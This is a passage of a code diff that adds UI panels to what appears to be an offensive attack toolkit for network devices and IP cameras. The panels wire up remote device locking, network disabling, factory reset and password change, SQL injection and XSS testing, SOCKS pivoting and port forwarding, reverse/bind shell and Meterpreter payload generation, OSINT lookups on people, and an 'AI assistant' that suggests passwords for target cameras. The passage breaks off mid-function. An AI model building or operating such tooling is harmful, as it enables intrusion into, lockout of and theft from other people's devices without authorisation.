+      const ip = getIp(); if (!ip) return toast("IP required", "bad");
+      try {
+        const r = JSON.parse(window.RemoteEliteBridge.startPivot(ip, 22));
+        $("#remoteExploitResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🔗 PIVOT ESTABLISHED</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+  }
+
+  // ============ WEB SECURITY PANEL ============
+  function buildWebSecurityPanel() {
+    const html = `
+      <div class="card">
+        <h2><span class="num">1</span> TARGET URL</h2>
+        <div class="row">
+          <input id="webUrl" placeholder="https://example.com" value="https://example.com" style="flex:2">
+          <input id="webTimeout" type="number" value="5000" style="max-width:100px">
+        </div>
+        <div class="row" style="margin-top:8px">
+          <button id="btnWebScan" class="ok">🔍 SCAN</button>
+          <button id="btnWebCMS" class="ghost">🎨 CMS</button>
+          <button id="btnWebHeaders" class="ghost">📋 HEADERS</button>
+        </div>
+        <div class="row" style="margin-top:8px">
+          <button id="btnWebRobots" class="ghost">🤖 ROBOTS</button>
+          <button id="btnWebSitemap" class="ghost">🗺 SITEMAP</button>
+          <button id="btnWebSSL" class="ghost">🔒 SSL</button>
+        </div>
+        <div class="row" style="margin-top:8px">
+          <button id="btnWebWhois" class="ghost">📞 WHOIS</button>
+          <button id="btnWebDNS" class="ghost">🌐 DNS</button>
+        </div>
+        <div id="webScanResult" style="margin-top:10px"></div>
+      </div>
+
+      <div class="card">
+        <h2><span class="num">2</span> VULNERABILITY SCAN</h2>
+        <div class="row">
+          <input id="webParam" placeholder="Parameter (e.g. id, q)" value="id" style="flex:1">
+        </div>
+        <div class="row" style="margin-top:8px">
+          <button id="btnWebSQLi" class="danger">💉 SQL INJECTION</button>
+          <button id="btnWebXSS" class="danger">💉 XSS</button>
+        </div>
+        <div id="webVulnResult" style="margin-top:10px"></div>
+      </div>`;
+    return buildSimplePanel("websecurity", html, setupWebSecurityModule);
+  }
+
+  function setupWebSecurityModule() {
+    const getUrl = () => $("#webUrl").value.trim();
+    const getTimeout = () => parseInt($("#webTimeout").value || "5000", 10);
+
+    $("#btnWebScan")?.addEventListener("click", () => {
+      $("#webScanResult").innerHTML = '<div class="spinner"></div> Scanning...';
+      try {
+        const r = JSON.parse(window.WebSecurityBridge.scanUrl(getUrl(), getTimeout()));
+        if (r.success) {
+          $("#webScanResult").innerHTML = `
+            <div class="result ok">
+              <div class="title">✅ SCAN COMPLETE</div>
+              <div class="kv">
+                <dt>Status</dt><dd>${r.status_code}</dd>
+                <dt>Server</dt><dd>${escapeHtml(r.server || "?")}</dd>
+                <dt>Powered By</dt><dd>${escapeHtml(r.powered_by || "?")}</dd>
+              </div>
+              <div class="terminal-scroll" style="margin-top:8px">${escapeHtml(JSON.stringify(r.headers, null, 2))}</div>
+            </div>`;
+        } else {
+          $("#webScanResult").innerHTML = `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+        }
+      } catch (e) { $("#webScanResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnWebCMS")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.WebSecurityBridge.detectCMS(getUrl(), getTimeout()));
+        $("#webScanResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🎨 CMS</div><div class="hint">${escapeHtml(r.cms)}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnWebHeaders")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.WebSecurityBridge.checkSecurityHeaders(getUrl(), getTimeout()));
+        if (r.success) {
+          const html = Object.entries(r.headers).map(([k, v]) => `
+            <div style="padding:4px 8px;border-bottom:1px solid var(--border2);font-family:var(--mono);font-size:.72rem">
+              <b style="color:var(--neon)">${escapeHtml(k)}</b>: ${escapeHtml(v)}
+            </div>
+          `).join("");
+          $("#webScanResult").innerHTML = `<div class="result ok"><div class="title">📋 SECURITY HEADERS</div><div style="margin-top:8px">${html}</div></div>`;
+        }
+      } catch (e) {}
+    });
+
+    $("#btnWebRobots")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.WebSecurityBridge.checkRobots(getUrl(), getTimeout()));
+        $("#webScanResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🤖 ROBOTS.TXT</div><div class="terminal-scroll">${escapeHtml(r.content)}</div></div>`
+          : `<div class="result bad"><div class="title">❌ No robots.txt</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnWebSitemap")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.WebSecurityBridge.checkSitemap(getUrl(), getTimeout()));
+        $("#webScanResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🗺 SITEMAP</div><div class="terminal-scroll">${escapeHtml(r.content)}</div></div>`
+          : `<div class="result bad"><div class="title">❌ No sitemap</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnWebSSL")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.WebSecurityBridge.checkSsl(getUrl()));
+        $("#webScanResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🔒 SSL</div><div class="kv"><dt>Subject</dt><dd>${escapeHtml(r.subject)}</dd><dt>Issuer</dt><dd>${escapeHtml(r.issuer)}</dd></div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnWebWhois")?.addEventListener("click", () => {
+      try {
+        const domain = new URL(getUrl()).hostname;
+        const r = JSON.parse(window.WebSecurityBridge.checkWhois(domain));
+        $("#webScanResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">📞 WHOIS</div><div class="terminal-scroll">${escapeHtml(r.data)}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnWebDNS")?.addEventListener("click", () => {
+      try {
+        const domain = new URL(getUrl()).hostname;
+        const r = JSON.parse(window.WebSecurityBridge.checkDns(domain));
+        $("#webScanResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🌐 DNS</div><div class="terminal-scroll">${(r.addresses || []).join("<br>")}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnWebSQLi")?.addEventListener("click", () => {
+      const param = $("#webParam").value.trim();
+      $("#webVulnResult").innerHTML = '<div class="spinner"></div> Testing SQLi...';
+      try {
+        const r = JSON.parse(window.WebSecurityBridge.testSqlInjection(getUrl(), param, getTimeout()));
+        $("#webVulnResult").innerHTML = r.vulnerable
+          ? `<div class="result ok"><div class="title">💉 SQL INJECTION FOUND!</div><div class="hint">Payloads: ${r.payloads.join(", ")}</div></div>`
+          : `<div class="result bad"><div class="title">✅ No SQLi found</div></div>`;
+      } catch (e) { $("#webVulnResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnWebXSS")?.addEventListener("click", () => {
+      const param = $("#webParam").value.trim();
+      $("#webVulnResult").innerHTML = '<div class="spinner"></div> Testing XSS...';
+      try {
+        const r = JSON.parse(window.WebSecurityBridge.testXss(getUrl(), param, getTimeout()));
+        $("#webVulnResult").innerHTML = r.vulnerable
+          ? `<div class="result ok"><div class="title">💉 XSS FOUND!</div><div class="hint">Payloads: ${r.payloads.join(", ")}</div></div>`
+          : `<div class="result bad"><div class="title">✅ No XSS found</div></div>`;
+      } catch (e) { $("#webVulnResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+  }
+
+  // ============ OSINT ELITE PANEL ============
+  function buildOSINTPanel() {
+    const html = `
+      <div class="card">
+        <h2><span class="num">1</span> USERNAME SEARCH</h2>
+        <div class="row">
+          <input id="osintUsername" placeholder="username" value="ali" style="flex:2">
+          <button id="btnOsintUsername" class="ok">🔍 SEARCH</button>
+        </div>
+        <div id="osintUsernameResult" style="margin-top:10px"></div>
+      </div>
+
+      <div class="card">
+        <h2><span class="num">2</span> BREACH CHECK</h2>
+        <div class="row">
+          <input id="osintEmail" placeholder="email@example.com" style="flex:2">
+          <button id="btnOsintEmail" class="ok">📧 CHECK</button>
+        </div>
+        <div id="osintEmailResult" style="margin-top:10px"></div>
+      </div>
+
+      <div class="card">
+        <h2><span class="num">3</span> PASSWORD BREACH</h2>
+        <div class="row">
+          <input id="osintPassword" type="text" placeholder="Password (sent as SHA1 hash)" style="flex:2">
+          <button id="btnOsintPassword" class="ok">🔐 CHECK</button>
+        </div>
+        <div class="hint">پسورد به‌صورت هش SHA-1 ارسال می‌شه (k-anonymity)</div>
+        <div id="osintPasswordResult" style="margin-top:10px"></div>
+      </div>
+
+      <div class="card">
+        <h2><span class="num">4</span> IP / DOMAIN / PHONE</h2>
+        <div class="row">
+          <input id="osintIp" placeholder="8.8.8.8" value="8.8.8.8" style="flex:2">
+          <button id="btnOsintIp" class="ghost">🌍 IP</button>
+        </div>
+        <div class="row" style="margin-top:8px">
+          <input id="osintDomain" placeholder="example.com" style="flex:2">
+          <button id="btnOsintDomain" class="ghost">🌐 WHOIS</button>
+        </div>
+        <div class="row" style="margin-top:8px">
+          <input id="osintPhone" placeholder="+989123456789" style="flex:2">
+          <button id="btnOsintPhone" class="ghost">📱 PHONE</button>
+        </div>
+        <div id="osintOtherResult" style="margin-top:10px"></div>
+      </div>`;
+    return buildSimplePanel("osint", html, setupOSINTModule);
+  }
+
+  function setupOSINTModule() {
+    $("#btnOsintUsername")?.addEventListener("click", () => {
+      const u = $("#osintUsername").value.trim();
+      if (!u) return toast("Username required", "bad");
+      $("#osintUsernameResult").innerHTML = '<div class="spinner"></div> Searching 18+ sites...';
+      try {
+        const r = JSON.parse(window.OSINTEliteBridge.searchUsername(u));
+        const found = r.filter(x => x.found);
+        $("#osintUsernameResult").innerHTML = `
+          <div class="result ok">
+            <div class="title">✅ Found ${found.length}/${r.length} sites</div>
+            <div style="margin-top:8px">
+              ${r.map(x => `
+                <div style="padding:4px 8px;border:1px solid ${x.found ? 'var(--ok)' : 'var(--border2)'};
+                  border-radius:6px;margin-bottom:3px;background:${x.found ? 'rgba(0,255,100,.1)' : 'var(--glass-sm)'}">
+                  <span style="font-family:var(--mono);font-size:.7rem;color:${x.found ? 'var(--ok)' : 'var(--muted)'}">
+                    ${x.found ? '✅' : '❌'} ${escapeHtml(x.site)}: ${escapeHtml(x.url)}
+                  </span>
+                </div>
+              `).join("")}
+            </div>
+          </div>`;
+      } catch (e) { $("#osintUsernameResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnOsintEmail")?.addEventListener("click", () => {
+      const e = $("#osintEmail").value.trim();
+      if (!e) return toast("Email required", "bad");
+      $("#osintEmailResult").innerHTML = '<div class="spinner"></div> Checking HaveIBeenPwned...';
+      try {
+        const r = JSON.parse(window.OSINTEliteBridge.checkBreach(e));
+        if (r.success) {
+          $("#osintEmailResult").innerHTML = r.breached
+            ? `<div class="result ok"><div class="title">⚠️ BREACHED</div><div class="terminal-scroll">${escapeHtml(r.data)}</div></div>`
+            : `<div class="result ok"><div class="title">✅ Not breached</div></div>`;
+        } else {
+          $("#osintEmailResult").innerHTML = `<div class="result bad"><div class="title">❌ ${r.error || "API error"}</div></div>`;
+        }
+      } catch (e) { $("#osintEmailResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnOsintPassword")?.addEventListener("click", () => {
+      const p = $("#osintPassword").value;
+      if (!p) return toast("Password required", "bad");
+      $("#osintPasswordResult").innerHTML = '<div class="spinner"></div> Checking k-anonymity...';
+      try {
+        const r = JSON.parse(window.OSINTEliteBridge.checkPasswordBreach(p));
+        if (r.success) {
+          $("#osintPasswordResult").innerHTML = r.breached
+            ? `<div class="result bad"><div class="title">⚠️ PASSWORD BREACHED</div><div class="hint">Found ${r.count.toLocaleString()} times in leaks</div></div>`
+            : `<div class="result ok"><div class="title">✅ Not in breach database</div></div>`;
+        } else {
+          $("#osintPasswordResult").innerHTML = `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+        }
+      } catch (e) { $("#osintPasswordResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnOsintIp")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.OSINTEliteBridge.getIpInfo($("#osintIp").value.trim()));
+        $("#osintOtherResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🌍 IP INFO</div><div class="terminal-scroll">${escapeHtml(r.data)}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnOsintDomain")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.OSINTEliteBridge.domainWhois($("#osintDomain").value.trim()));
+        $("#osintOtherResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🌐 WHOIS</div><div class="terminal-scroll">${escapeHtml(r.data)}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnOsintPhone")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.OSINTEliteBridge.phoneLookup($("#osintPhone").value.trim()));
+        $("#osintOtherResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">📱 PHONE</div><div class="terminal-scroll">${escapeHtml(r.data)}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error || "API key required"}</div></div>`;
+      } catch (e) {}
+    });
+  }
+
+  // ============ LOCK PANEL ============
+  function buildLockPanel() {
+    const html = `
+      <div class="card">
+        <h2><span class="num">1</span> TARGET & AUTH</h2>
+        <div class="row">
+          <input id="lockIp" placeholder="192.168.1.50" style="flex:2">
+          <input id="lockPort" type="number" value="80" style="max-width:100px">
+        </div>
+        <div class="row" style="margin-top:8px">
+          <input id="lockUser" placeholder="admin" value="admin" style="flex:1">
+          <input id="lockPass" placeholder="password" type="text" style="flex:1">
+        </div>
+      </div>
+      <div class="card">
+        <h2><span class="num">2</span> LOCK ACTIONS</h2>
+        <div class="control-grid">
+          <button class="control-btn" id="btnLockLock">🔒 LOCK</button>
+          <button class="control-btn" id="btnLockDisableNet">📴 DISABLE NET</button>
+          <button class="control-btn" id="btnLockBlockAdmin">🚫 BLOCK ADMIN</button>
+          <button class="control-btn" id="btnLockKillSessions">💀 KILL SESSIONS</button>
+          <button class="control-btn" id="btnLockReboot">🔄 REBOOT</button>
+          <button class="control-btn" id="btnLockFactoryReset">⚠️ FACTORY RESET</button>
+        </div>
+        <div id="lockResult" style="margin-top:10px"></div>
+      </div>
+      <div class="card">
+        <h2><span class="num">3</span> CHANGE PASSWORD</h2>
+        <div class="row">
+          <input id="lockNewPass" type="text" placeholder="New password" style="flex:1">
+          <button id="btnLockChangePass" class="danger">🔑 CHANGE</button>
+        </div>
+        <div id="lockPassResult" style="margin-top:10px"></div>
+      </div>`;
+    return buildSimplePanel("lock", html, setupLockModule);
+  }
+
+  function setupLockModule() {
+    const getTarget = () => ({
+      ip: $("#lockIp").value.trim(),
+      port: parseInt($("#lockPort").value || "80", 10),
+      user: $("#lockUser").value.trim(),
+      pass: $("#lockPass").value
+    });
+
+    const runAction = (fn, resultEl) => {
+      const t = getTarget();
+      if (!t.ip) return toast("IP required", "bad");
+      try {
+        const r = JSON.parse(fn(t));
+        $(resultEl).innerHTML = r.success
+          ? `<div class="result ok"><div class="title">✅ SUCCESS</div><div class="hint">Status: ${r.status || 200}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error || "Failed"}</div></div>`;
+      } catch (e) { $(resultEl).innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    };
+
+    $("#btnLockLock")?.addEventListener("click", () => runAction(t => window.LockBridge.lockDevice(t.ip, t.port, t.user, t.pass), "#lockResult"));
+    $("#btnLockDisableNet")?.addEventListener("click", () => runAction(t => window.LockBridge.disableNetwork(t.ip, t.port, t.user, t.pass), "#lockResult"));
+    $("#btnLockBlockAdmin")?.addEventListener("click", () => runAction(t => window.LockBridge.blockAdmin(t.ip, t.port, t.user, t.pass), "#lockResult"));
+    $("#btnLockKillSessions")?.addEventListener("click", () => runAction(t => window.LockBridge.killSessions(t.ip, t.port, t.user, t.pass), "#lockResult"));
+    $("#btnLockReboot")?.addEventListener("click", () => runAction(t => window.LockBridge.reboot(t.ip, t.port, t.user, t.pass), "#lockResult"));
+    $("#btnLockFactoryReset")?.addEventListener("click", () => {
+      if (!confirm("Factory reset device?")) return;
+      runAction(t => window.LockBridge.factoryReset(t.ip, t.port, t.user, t.pass), "#lockResult");
+    });
+
+    $("#btnLockChangePass")?.addEventListener("click", () => {
+      const t = getTarget();
+      const np = $("#lockNewPass").value;
+      if (!t.ip || !np) return toast("IP and New Password required", "bad");
+      try {
+        const r = JSON.parse(window.LockBridge.changePassword(t.ip, t.port, t.user, t.pass, np));
+        $("#lockPassResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">✅ PASSWORD CHANGED</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error || "Failed"}</div></div>`;
+      } catch (e) { $("#lockPassResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+  }
+
+  // ============ NETWORK MAP PANEL ============
+  function buildNetworkMapPanel() {
+    const html = `
+      <div class="card">
+        <h2><span class="num">1</span> BUILD MAP</h2>
+        <div class="row">
+          <input id="mapSubnet" placeholder="192.168.1" value="192.168.1" style="flex:2">
+          <button id="btnMapBuild" class="ok">🗺 BUILD FROM ARP</button>
+        </div>
+        <div class="row" style="margin-top:8px">
+          <button id="btnMapClear" class="danger">🗑 CLEAR</button>
+          <button id="btnMapShow" class="ghost">📊 SHOW GRAPH</button>
+        </div>
+        <div id="mapResult" style="margin-top:10px"></div>
+      </div>`;
+    return buildSimplePanel("networkmap", html, setupNetworkMapModule);
+  }
+
+  function setupNetworkMapModule() {
+    $("#btnMapBuild")?.addEventListener("click", () => {
+      const subnet = $("#mapSubnet").value.trim();
+      try {
+        const r = JSON.parse(window.NetworkMapBridge.buildFromArp(subnet));
+        if (r.success) {
+          const nodes = r.nodes || [];
+          $("#mapResult").innerHTML = `
+            <div class="result ok">
+              <div class="title">🗺 ${nodes.length} DEVICES MAPPED</div>
+              <div class="terminal-scroll" style="margin-top:8px">
+                ${nodes.map(n => `• ${n.label} (${n.mac || 'unknown'})`).join("<br>")}
+              </div>
+            </div>`;
+        }
+      } catch (e) {}
+    });
+
+    $("#btnMapClear")?.addEventListener("click", () => {
+      window.NetworkMapBridge.clearGraph();
+      $("#mapResult").innerHTML = "";
+      toast("Map cleared", "ok");
+    });
+
+    $("#btnMapShow")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.NetworkMapBridge.getGraph());
+        $("#mapResult").innerHTML = `<div class="result ok"><div class="title">📊 GRAPH</div><div class="terminal-scroll">${escapeHtml(JSON.stringify(r, null, 2))}</div></div>`;
+      } catch (e) {}
+    });
+  }
+
+  // ============ MONITORING PANEL ============
+  function buildMonitoringPanel() {
+    const html = `
+      <div class="card">
+        <h2><span class="num">1</span> MONITOR DEVICE</h2>
+        <div class="row">
+          <input id="monIp" placeholder="192.168.1.1" style="flex:2">
+          <input id="monPort" type="number" value="80" style="max-width:100px">
+        </div>
+        <div class="row" style="margin-top:8px">
+          <label style="flex:1"><span class="hint">Interval (sec)</span>
+            <input id="monInterval" type="number" value="30" style="width:100%"></label>
+          <button id="btnMonStart" class="ok">▶ START</button>
+          <button id="btnMonStop" class="danger">■ STOP</button>
+        </div>
+        <button id="btnMonAlerts" class="ghost" style="margin-top:8px;width:100%">🔔 VIEW ALERTS</button>
+        <button id="btnMonClear" class="ghost" style="margin-top:8px;width:100%">🗑 CLEAR ALERTS</button>
+        <div id="monResult" style="margin-top:10px"></div>
+      </div>`;
+    return buildSimplePanel("monitoring", html, setupMonitoringModule);
+  }
+
+  function setupMonitoringModule() {
+    $("#btnMonStart")?.addEventListener("click", () => {
+      const ip = $("#monIp").value.trim();
+      const port = parseInt($("#monPort").value || "80", 10);
+      const interval = parseInt($("#monInterval").value || "30", 10);
+      if (!ip) return toast("IP required", "bad");
+      try {
+        const r = JSON.parse(window.MonitoringBridge.startMonitor(ip, port, interval));
+        $("#monResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">▶ MONITORING</div><div class="hint">${ip}:${port} every ${interval}s</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnMonStop")?.addEventListener("click", () => {
+      window.MonitoringBridge.stopMonitor();
+      $("#monResult").innerHTML = `<div class="result bad"><div class="title">■ STOPPED</div></div>`;
+    });
+
+    $("#btnMonAlerts")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.MonitoringBridge.getAlerts());
+        $("#monResult").innerHTML = r.length > 0
+          ? `<div class="result ok"><div class="title">🔔 ${r.length} ALERTS</div><div class="terminal-scroll" style="margin-top:8px">${r.map(a => `• ${a.ip}:${a.port} — ${a.type}`).join("<br>")}</div></div>`
+          : `<div class="result"><div class="title">No alerts</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnMonClear")?.addEventListener("click", () => {
+      window.MonitoringBridge.clearAlerts();
+      $("#monResult").innerHTML = "";
+      toast("Alerts cleared", "ok");
+    });
+  }
+
+  // ============ BACKUP PANEL ============
+  function buildBackupPanel() {
+    const html = `
+      <div class="card">
+        <h2><span class="num">1</span> SAVE BACKUP</h2>
+        <div class="row">
+          <input id="backupName" placeholder="backup_name" value="my_backup" style="flex:2">
+          <button id="btnBackupSave" class="ok">💾 SAVE</button>
+        </div>
+        <div class="hint" style="margin-top:6px">داده‌های Reports و Credentials ذخیره می‌شوند</div>
+        <div id="backupSaveResult" style="margin-top:10px"></div>
+      </div>
+      <div class="card">
+        <h2><span class="num">2</span> LOAD / MANAGE</h2>
+        <button id="btnBackupList" class="ghost" style="width:100%">📋 LIST BACKUPS</button>
+        <div id="backupListResult" style="margin-top:10px"></div>
+      </div>`;
+    return buildSimplePanel("backup", html, setupBackupModule);
+  }
+
+  function setupBackupModule() {
+    $("#btnBackupSave")?.addEventListener("click", () => {
+      const name = $("#backupName").value.trim();
+      if (!name) return toast("Name required", "bad");
+      const data = {
+        reports: loadReports(),
+        credentials: JSON.parse(localStorage.getItem("wolf_credentials") || "{}"),
+        settings: JSON.parse(localStorage.getItem("wolf_settings") || "{}"),
+        ts: Date.now()
+      };
+      try {
+        const r = JSON.parse(window.BackupBridge.saveBackup(name, JSON.stringify(data)));
+        $("#backupSaveResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">💾 SAVED</div><div class="hint">${escapeHtml(r.path || "")}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnBackupList")?.addEventListener("click", () => {
+      try {
+        const r = JSON.parse(window.BackupBridge.listBackups());
+        if (r.success) {
+          const backups = r.backups || [];
+          $("#backupListResult").innerHTML = backups.length > 0
+            ? `<div class="result ok"><div class="title">📋 ${backups.length} BACKUPS</div><div class="terminal-scroll" style="margin-top:8px">${backups.map(b => `• ${b.name} (${(b.size/1024).toFixed(1)} KB)`).join("<br>")}</div></div>`
+            : `<div class="result"><div class="title">No backups</div></div>`;
+        }
+      } catch (e) {}
+    });
+  }
+
+  // ============ EXPLOIT PANEL ============
+  function buildExploitPanel() {
+    const html = `
+      <div class="card">
+        <h2><span class="num">1</span> CVE LOOKUP</h2>
+        <div class="row">
+          <input id="exploitVendor" placeholder="Hikvision" style="flex:1">
+          <input id="exploitProduct" placeholder="Camera" style="flex:1">
+          <button id="btnExploitCVE" class="ok">🔎 FIND</button>
+        </div>
+        <div id="exploitCVEResult" style="margin-top:10px"></div>
+      </div>
+      <div class="card">
+        <h2><span class="num">2</span> PAYLOAD GENERATOR</h2>
+        <div class="row">
+          <select id="exploitType" style="flex:1">
+            <option value="reverse_shell">Reverse Shell</option>
+            <option value="bind_shell">Bind Shell</option>
+            <option value="meterpreter">Meterpreter</option>
+          </select>
+          <input id="exploitLhost" placeholder="LHOST" value="192.168.1.10" style="flex:1">
+          <input id="exploitLport" type="number" value="4444" style="max-width:80px">
+        </div>
+        <button id="btnExploitPayload" class="ok" style="margin-top:8px;width:100%">📦 GENERATE</button>
+        <div id="exploitPayloadResult" style="margin-top:10px"></div>
+      </div>`;
+    return buildSimplePanel("exploit", html, setupExploitModule);
+  }
+
+  function setupExploitModule() {
+    $("#btnExploitCVE")?.addEventListener("click", () => {
+      const v = $("#exploitVendor").value.trim();
+      const p = $("#exploitProduct").value.trim();
+      try {
+        const r = JSON.parse(window.ExploitBridge.getCVEExploits(v, p));
+        $("#exploitCVEResult").innerHTML = r.length > 0
+          ? `<div class="result ok"><div class="title">🔎 ${r.length} CVE FOUND</div><div class="terminal-scroll" style="margin-top:8px">${r.map(c => `• ${c.cve} — ${c.name}<br>  ${c.description}`).join("<br><br>")}</div></div>`
+          : `<div class="result bad"><div class="title">No CVEs found</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnExploitPayload")?.addEventListener("click", () => {
+      const type = $("#exploitType").value;
+      const lhost = $("#exploitLhost").value.trim();
+      const lport = parseInt($("#exploitLport").value || "4444", 10);
+      try {
+        const r = JSON.parse(window.ExploitBridge.generatePayload(type, lhost, lport));
+        $("#exploitPayloadResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">📦 PAYLOAD</div><div class="terminal-scroll">${escapeHtml(r.payload)}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+  }
+
+  // ============ PIVOT PANEL ============
+  function buildPivotPanel() {
+    const html = `
+      <div class="card">
+        <h2><span class="num">1</span> SOCKS PROXY</h2>
+        <div class="row">
+          <input id="pivotLocalPort" type="number" value="1080" style="flex:1">
+          <button id="btnPivotSocksStart" class="ok">▶ START</button>
+          <button id="btnPivotSocksStop" class="danger">■ STOP</button>
+        </div>
+        <div id="pivotSocksResult" style="margin-top:10px"></div>
+      </div>
+      <div class="card">
+        <h2><span class="num">2</span> PORT FORWARD</h2>
+        <div class="row">
+          <input id="pivotLocalP" type="number" value="8080" placeholder="Local Port" style="flex:1">
+          <input id="pivotRemoteIp" placeholder="Remote IP" style="flex:1">
+          <input id="pivotRemoteP" type="number" value="80" placeholder="Remote Port" style="flex:1">
+        </div>
+        <button id="btnPivotForward" class="ok" style="margin-top:8px;width:100%">🔗 START FORWARD</button>
+        <div id="pivotForwardResult" style="margin-top:10px"></div>
+      </div>`;
+    return buildSimplePanel("pivot", html, setupPivotModule);
+  }
+
+  function setupPivotModule() {
+    $("#btnPivotSocksStart")?.addEventListener("click", () => {
+      const port = parseInt($("#pivotLocalPort").value || "1080", 10);
+      try {
+        const r = JSON.parse(window.PivotBridge.startSocksProxy(port));
+        $("#pivotSocksResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">▶ SOCKS RUNNING</div><div class="hint">Port ${r.port}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+
+    $("#btnPivotSocksStop")?.addEventListener("click", () => {
+      window.PivotBridge.stopSocksProxy();
+      $("#pivotSocksResult").innerHTML = `<div class="result bad"><div class="title">■ STOPPED</div></div>`;
+    });
+
+    $("#btnPivotForward")?.addEventListener("click", () => {
+      const lp = parseInt($("#pivotLocalP").value || "8080", 10);
+      const rip = $("#pivotRemoteIp").value.trim();
+      const rp = parseInt($("#pivotRemoteP").value || "80", 10);
+      try {
+        const r = JSON.parse(window.PivotBridge.portForward(lp, rip, rp));
+        $("#pivotForwardResult").innerHTML = r.success
+          ? `<div class="result ok"><div class="title">🔗 FORWARDING</div><div class="hint">${lp} → ${rip}:${rp}</div></div>`
+          : `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+      } catch (e) {}
+    });
+  }
+
+  // ============ AI PANEL ============
+  function buildAIPanel() {
+    const html = `
+      <div class="card">
+        <h2><span class="num">1</span> AI ASSISTANT</h2>
+        <div class="row">
+          <input id="aiPrompt" placeholder="Describe your target..." value="Hikvision V5.6.3 camera" style="flex:2">
+          <button id="btnAiSuggest" class="ok">💡 SUGGEST</button>
+        </div>
+        <button id="btnAiAnalyze" class="ghost" style="margin-top:8px;width:100%">🔍 ANALYZE DEVICE</button>
+        <div id="aiResult" style="margin-top:10px"></div>
+      </div>`;
+    return buildSimplePanel("ai", html, setupAIModule);
+  }
+
+  function setupAIModule() {
+    $("#btnAiSuggest")?.addEventListener("click", () => {
+      const prompt = $("#aiPrompt").value.trim();
+      $("#aiResult").innerHTML = '<div class="spinner"></div> AI thinking...';
+      try {
+        const r = JSON.parse(window.AIBridge.suggestPasswords(prompt));
+        if (r.success) {
+          $("#aiResult").innerHTML = `<div class="result ok"><div class="title">💡 AI SUGGESTIONS</div><div class="terminal-scroll">${(r.passwords || []).join("<br>")}</div></div>`;
+        } else {
+          $("#aiResult").innerHTML = `<div class="result bad"><div class="title">❌ ${r.error}</div></div>`;
+        }
+      } catch (e) { $("#aiResult").innerHTML = `<div class="result bad"><div class="title">❌ ${e.message}</div></div>`; }
+    });
+
+    $("#btnAiAnalyze")?.addEventListener("click", () => {
+      const info = $("#aiPrompt").value.trim();
+      $("#aiResult").innerHTML = '<div class="spinner"></div> AI analyzing...';
+      try {
+        const r = JSON.parse(window.AIBridge.analyzeDevice(info));
+        if (r.success) {
